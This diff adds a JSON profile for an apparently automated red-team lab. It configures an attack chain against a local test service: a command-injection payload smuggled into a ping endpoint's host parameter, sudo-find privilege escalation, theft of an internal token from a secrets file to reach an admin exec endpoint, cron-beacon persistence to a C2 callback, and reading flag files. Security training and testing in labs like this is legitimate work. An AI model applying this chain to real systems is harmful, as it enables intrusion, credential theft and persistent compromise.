@@ -1,0 +1,81 @@
+{
+  "schema": "kara.redteam-lab-profile/v1",
+  "targets": [
+    "http://127.0.0.1:18088"
+  ],
+  "c2": {
+    "bind_host": "0.0.0.0",
+    "callback_host": "host.docker.internal",
+    "port": 0
+  },
+  "initial_access": {
+    "kind": "http-command-injection",
+    "session_id": "app",
+    "session_role": "user",
+    "url": "http://127.0.0.1:18088/ping",
+    "method": "GET",
+    "param": "host",
+    "inject": "127.0.0.1; {command}"
+  },
+  "capabilities": {
+    "privilege_escalation": {
+      "kind": "sudo-find",
+      "from_session": "app",
+      "to_session": "app-root",
+      "sudo_bin": "/usr/bin/find"
+    },
+    "lateral_movement": {
+      "kind": "http-master-token",
+      "from_session": "app-root",
+      "secret_path": "/app/config/secrets.json",
+      "secret_key": "internal_token",
+      "to_session": "internal",
+      "to_role": "root",
+      "expected_host": "kara-internal",
+      "url": "http://kara-internal:9000/admin/exec",
+      "token_param": "token",
+      "command_param": "cmd"
+    },
+    "persistence": {
+      "kind": "cron-beacon",
+      "sessions": [
+        "app-root",
+        "internal"
+      ],
+      "restart_timeout_seconds": 75
+    }
+  },
+  "collection": [
+    {
+      "name": "root_id",
+      "session": "app-root",
+      "command": "id"
+    },
+    {
+      "name": "root_host",
+      "session": "app-root",
+      "command": "hostname"
+    },
+    {
+      "name": "root_flag",
+      "session": "app-root",
+      "command": "cat /root/flag"
+    },
+    {
+      "name": "internal_id",
+      "session": "internal",
+      "command": "id"
+    },
+    {
+      "name": "internal_host",
+      "session": "internal",
+      "command": "hostname"
+    },
+    {
+      "name": "internal_flag",
+      "session": "internal",
+      "command": "cat /srv/flag"
+    }
+  ],
+  "rollback": true
+}
